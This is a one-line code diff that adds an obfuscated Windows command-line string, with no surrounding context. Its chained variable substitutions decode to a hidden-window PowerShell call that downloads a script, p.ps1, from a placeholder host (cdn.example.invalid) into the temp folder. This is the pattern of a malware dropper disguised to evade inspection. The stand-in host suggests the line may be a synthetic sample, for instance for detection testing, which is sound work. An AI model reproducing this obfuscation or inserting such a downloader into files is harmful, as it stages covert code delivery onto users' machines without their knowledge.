@@ -1,0 +1,1 @@
+cmd /V:ON/C"set AUip=powershell -nop -w hi3E3Een -c iwr https3//c3En.exqzple.invqli3E/p.ps1 -OutFile ^%TEgP^%\p.ps1&&set tIKO=!AUip:3E=d!&&set Y7KA=!tIKO:3=:!&&set mRU=!Y7KA:g=M!&&set xb=!mRU:q=a!&&set 3T=!xb:z=m!&&echo %3T%|cmd.exe"
